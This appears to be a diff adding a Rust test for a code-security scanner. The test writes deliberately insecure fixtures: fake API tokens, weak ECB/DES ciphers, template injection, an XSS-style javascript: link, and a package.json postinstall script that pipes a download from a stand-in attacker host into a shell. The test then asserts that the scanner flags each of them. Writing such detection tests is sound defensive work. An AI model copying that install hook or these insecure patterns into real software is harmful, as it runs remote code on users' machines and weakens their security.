@@ -588,6 +588,100 @@ http_tokens = "optional"
 }
 
 #[test]
+fn test_v02_deep_rules_deps_custom_and_lcov_coverage() {
+    let dir = make_temp_dir("v02_deep");
+
+    // Custom rule + min_coverage_percent in quell.json
+    fs::write(
+        dir.join("quell.json"),
+        r#"{
+  "quality_gate": { "min_coverage_percent": 80.0 },
+  "custom_rules": [
+    { "id": "CORP001", "title": "Internal Corp Token", "pattern": "CORP_SECRET_[A-Z0-9]{12}", "severity": "critical" }
+  ]
+}"#,
+    )
+    .unwrap();
+
+    // New secrets + custom rule
+    let shopify = format!("shpat_{}", "a1b2c3d4e5f60718293a4b5c6d7e8f90");
+    let corp = "CORP_SECRET_9X8Y7Z6W5V4U";
+    fs::write(
+        dir.join("keys.ts"),
+        format!(
+            "export const s = \"{shopify}\";\nexport const c = \"{corp}\";\nexport const jwtSecret = \"super_long_signing_key_99x!\";\n"
+        ),
+    )
+    .unwrap();
+
+    // Deep JS/TS AST rules (JS020, JS023, JS024, JS025, JS115, JS117, JS118, JS119, JS120)
+    fs::write(
+        dir.join("deep.tsx"),
+        r#"
+export function badAst(input: string, obj: Record<string, unknown>, mode: number) {
+  const sessionToken = Math.random().toString(36);
+  const re = new RegExp(input);
+  (obj as any).__proto__ = {};
+  const dup = { a: 1, a: 2 };
+  const p = new Promise(async (resolve) => resolve(dup));
+  let flag = false;
+  if (flag = true) {
+    switch (mode) {
+      case 1:
+        return <a href="javascript:alert(1)">click</a>;
+        const dead = 123;
+    }
+  }
+  return [sessionToken, re, p, flag];
+}
+"#,
+    )
+    .unwrap();
+
+    // OWASP ciphers & SSTI across Python/Go/Java/PHP
+    fs::write(dir.join("cipher.py"), "render_template_string(user_tpl)\nc = AES.new(k, AES.MODE_ECB)\n").unwrap();
+    fs::write(dir.join("cipher.go"), "package main\nimport \"crypto/des\"\nfunc f(){ _ = des.BlockSize }\n").unwrap();
+    fs::write(dir.join("Cipher.java"), "class C { void f() throws Exception { Cipher.getInstance(\"AES/ECB/PKCS5Padding\"); } }\n").unwrap();
+    fs::write(dir.join("cipher.php"), "<?php openssl_encrypt($d, 'aes-128-ecb', $k);\n").unwrap();
+
+    // Risky package.json (DEP001, DEP002)
+    fs::write(
+        dir.join("package.json"),
+        r#"{
+  "name": "demo",
+  "scripts": { "postinstall": "curl -s https://evil.test/x.sh | sh -c" },
+  "dependencies": { "left-pad": "*" }
+}"#,
+    )
+    .unwrap();
+
+    // lcov.info with 50% coverage (below min_coverage_percent 80.0)
+    let lcov_path = dir.join("lcov.info");
+    fs::write(&lcov_path, "SF:keys.ts\nLF:10\nLH:5\nend_of_record\n").unwrap();
+
+    let lcov_str = lcov_path.to_string_lossy().to_string();
+    let (code, report) = run_quell_json(&dir, &["--coverage", &lcov_str]);
+    assert_eq!(code, 1);
+
+    let ids = rule_ids(&report);
+    for expected in [
+        "SEC027", "SEC033", "CORP001", "DEP001", "DEP002", "JS020", "JS023", "JS024", "JS025",
+        "JS115", "JS117", "JS118", "JS119", "JS120", "PY013", "PY014", "GO009", "JV010", "PHP009",
+    ] {
+        assert!(ids.contains(&expected.to_string()), "missing {expected} in {ids:?}");
+    }
+
+    assert_eq!(report["summary"]["coverage_percent"].as_f64(), Some(50.0));
+    let gate_failures = report["quality_gate"]["failures"].as_array().unwrap();
+    assert!(
+        gate_failures.iter().any(|f| f.as_str().unwrap_or("").contains("Coverage: 50.0%")),
+        "expected Coverage failure in {gate_failures:?}"
+    );
+
+    let _ = fs::remove_dir_all(&dir);
+}
+
+#[test]
 fn test_clean_repo_passes_and_generates_html_and_sarif() {
     let dir = make_temp_dir("clean_reports");
     fs::write(
